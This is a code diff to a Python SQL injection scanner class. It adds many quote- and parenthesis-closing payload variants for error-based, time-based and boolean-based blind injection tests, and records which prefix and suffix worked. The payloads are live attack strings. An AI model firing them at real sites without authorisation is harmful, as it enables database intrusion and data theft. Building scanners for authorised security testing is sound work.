@@ -1344,21 +1344,33 @@ class SQLiScanner:
         base, params = self._parse_url(url)
         payloads = list(self.ERROR_PAYLOADS.get(dbms, self.ERROR_PAYLOADS["mysql"]))
         
-        # v3.6.6: Dynamic prefix detection — add numeric and double-quote variants
-        # The default payloads all start with ' — also try numeric and " contexts
+        # v7.0: Comprehensive prefix detection — all quoting and parenthesis contexts
+        # The default payloads all start with ' — generate variants for every context:
+        #   numeric (no quote), double-quote, single+paren, double-paren, dbl-quote+paren, etc.
         extra_prefixes = []
         for p in payloads[:6]:  # Generate variants for the first 6 payloads
             if p.startswith("'"):
-                # Numeric context (no quote)
-                numeric_p = p[1:]  # Strip leading quote
-                if numeric_p.startswith(" "):
-                    extra_prefixes.append(numeric_p)
-                # Double-quote context
-                dbl_p = '"' + p[1:]
-                extra_prefixes.append(dbl_p)
-                # Parenthesized context
-                paren_p = "') " + p[2:] if len(p) > 2 else p
-                extra_prefixes.append(paren_p)
+                remainder = p[1:]  # Everything after the leading quote
+                remainder2 = p[2:] if len(p) > 2 else ""
+                # Numeric context (no quote) — e.g.  AND (SELECT ...)
+                if remainder.startswith(" "):
+                    extra_prefixes.append(remainder)
+                # Double-quote context — e.g. " AND (SELECT ...)
+                extra_prefixes.append('"' + remainder)
+                # Single-paren close — e.g. ') AND (SELECT ...)
+                extra_prefixes.append("') " + remainder2)
+                # Double-paren close — e.g. ')) AND (SELECT ...)
+                extra_prefixes.append("')) " + remainder2)
+                # Triple-paren close — e.g. '))) AND (SELECT ...)
+                extra_prefixes.append("'))) " + remainder2)
+                # Double-quote + paren close — e.g. ") AND (SELECT ...)
+                extra_prefixes.append('") ' + remainder2)
+                # Double-quote + double-paren — e.g. ")) AND (SELECT ...)
+                extra_prefixes.append('")) ' + remainder2)
+                # Numeric + paren close — e.g. ) AND (SELECT ...)
+                if remainder.startswith(" "):
+                    extra_prefixes.append(") " + remainder2)
+                    extra_prefixes.append(")) " + remainder2)
         
         # Append variants after the original payloads
         payloads.extend(extra_prefixes)
@@ -1375,6 +1387,34 @@ class SQLiScanner:
             
             extracted = self._extract_error_data(body)
             if extracted:
+                # v7.0: Detect the actual prefix used in this payload
+                _detected_prefix = "'"
+                _detected_suffix = "-- -"
+                # Extract prefix from the payload itself
+                if payload.startswith("')))"):
+                    _detected_prefix = "')))"
+                elif payload.startswith("'))"):
+                    _detected_prefix = "'))"
+                elif payload.startswith("')"):
+                    _detected_prefix = "')"
+                elif payload.startswith('")'):
+                    _detected_prefix = '")'
+                elif payload.startswith('"'):
+                    _detected_prefix = '"'
+                elif payload.startswith("'"):
+                    _detected_prefix = "'"
+                elif payload.startswith("))"):
+                    _detected_prefix = "))"
+                elif payload.startswith(")"):
+                    _detected_prefix = ")"
+                elif payload[0:1].isdigit() or payload.startswith(" "):
+                    _detected_prefix = ""
+                if "-- -" in payload:
+                    _detected_suffix = "-- -"
+                elif "--" in payload:
+                    _detected_suffix = "--"
+                elif "#" in payload:
+                    _detected_suffix = "#"
                 result = SQLiResult(
                     url=url,
                     parameter=param_name,
@@ -1388,6 +1428,8 @@ class SQLiScanner:
                              "CAST" if "CAST" in payload else "error",
                     payload_used=payload,
                     confidence=0.95,
+                    prefix=_detected_prefix,
+                    suffix=_detected_suffix,
                 )
                 
                 val = extracted.get("extracted", "")
@@ -1660,7 +1702,17 @@ class SQLiScanner:
         baseline_time = sum(valid_baselines) / len(valid_baselines) if valid_baselines else 0
         
         for dbms, payloads in self.TIME_PAYLOADS.items():
-            for payload_template in payloads[:2]:  # Test first 2 per DBMS
+            # v7.0: Generate parenthesis-closed variants for each payload
+            expanded_payloads = []
+            for pt in payloads[:2]:  # Start with original first 2 per DBMS
+                expanded_payloads.append(pt)
+                if pt.startswith("'"):
+                    # ') close
+                    expanded_payloads.append("')" + pt[1:])
+                    # ')) close
+                    expanded_payloads.append("'))" + pt[1:])
+
+            for payload_template in expanded_payloads:
                 payload = payload_template.format(delay=delay)
                 
                 test_params = params.copy()
@@ -1693,6 +1745,19 @@ class SQLiScanner:
                             logger.debug(f"Time-based FP filter: delay=0 still took {zero_elapsed:.1f}s for {url}")
                             continue
                         
+                        # v7.0: Detect prefix from working payload
+                        _t_prefix = "'"
+                        if payload_template.startswith("'))"):
+                            _t_prefix = "'))"
+                        elif payload_template.startswith("')"):
+                            _t_prefix = "')"
+                        elif payload_template.startswith('"'):
+                            _t_prefix = '"'
+                        elif payload_template.startswith("'"):
+                            _t_prefix = "'"
+                        elif payload_template.startswith(" ") or payload_template[0:1].isdigit():
+                            _t_prefix = ""
+                        
                         result = SQLiResult(
                             url=url,
                             parameter=param_name,
@@ -1702,6 +1767,8 @@ class SQLiScanner:
                             technique=f"Time-based blind ({delay}s delay)",
                             payload_used=payload,
                             confidence=0.80,
+                            prefix=_t_prefix,
+                            suffix="-- -" if "-- -" in payload else "--" if "--" in payload else "",
                         )
                         logger.info(f"Time-based SQLi found: {url} param={param_name} dbms={dbms} "
                                     f"baseline={baseline_time:.1f}s injected={elapsed:.1f}s+{elapsed2:.1f}s")
@@ -1727,6 +1794,7 @@ class SQLiScanner:
         original_len = len(original_body)
         
         # Test pairs: (true_condition, false_condition)
+        # v7.0: Comprehensive prefix coverage — single/double/triple paren, double-quote+paren
         test_pairs = [
             ("' AND '1'='1", "' AND '1'='2"),
             (" AND 1=1", " AND 1=2"),
@@ -1735,9 +1803,16 @@ class SQLiScanner:
             ("') AND ('1'='1", "') AND ('1'='2"),
             # Double-quote context
             ('" AND "1"="1', '" AND "1"="2'),
-            # Parenthesized
+            # Parenthesized — single, double, triple
             ("') AND 1=1-- -", "') AND 1=2-- -"),
             ("')) AND 1=1-- -", "')) AND 1=2-- -"),
+            ("'))) AND 1=1-- -", "'))) AND 1=2-- -"),
+            # Double-quote + parenthesis contexts
+            ('") AND 1=1-- -', '") AND 1=2-- -'),
+            ('")) AND 1=1-- -', '")) AND 1=2-- -'),
+            # Numeric + parenthesis
+            (") AND 1=1-- -", ") AND 1=2-- -"),
+            (")) AND 1=1-- -", ")) AND 1=2-- -"),
             # OR-based (for pages that show data only on true)
             ("' OR 1=1-- -", "' OR 1=2-- -"),
             # LIKE-based
@@ -1771,6 +1846,20 @@ class SQLiScanner:
             false_diff = abs(false_len - original_len) / max(original_len, 1)
             
             if true_diff < 0.1 and false_diff > 0.2:
+                # v7.0: Detect prefix from the working true_payload
+                _b_prefix = "'"
+                if true_payload.startswith("')))"):
+                    _b_prefix = "')))"
+                elif true_payload.startswith("'))"):
+                    _b_prefix = "'))"
+                elif true_payload.startswith("')"):
+                    _b_prefix = "')"
+                elif true_payload.startswith('"'):
+                    _b_prefix = '"'
+                elif true_payload.startswith("'"):
+                    _b_prefix = "'"
+                elif true_payload.startswith(" ") or true_payload[0:1].isdigit():
+                    _b_prefix = ""
                 result = SQLiResult(
                     url=url,
                     parameter=param_name,
@@ -1780,8 +1869,10 @@ class SQLiScanner:
                     technique="Boolean-based blind",
                     payload_used=f"TRUE: {true_payload} | FALSE: {false_payload}",
                     confidence=0.70,
+                    prefix=_b_prefix,
+                    suffix="-- -" if "-- -" in true_payload else "--" if "--" in true_payload else "",
                 )
-                logger.info(f"Boolean-based SQLi found: {url} param={param_name}")
+                logger.info(f"Boolean-based SQLi found: {url} param={param_name} prefix={_b_prefix!r}")
                 return result
         
         return None
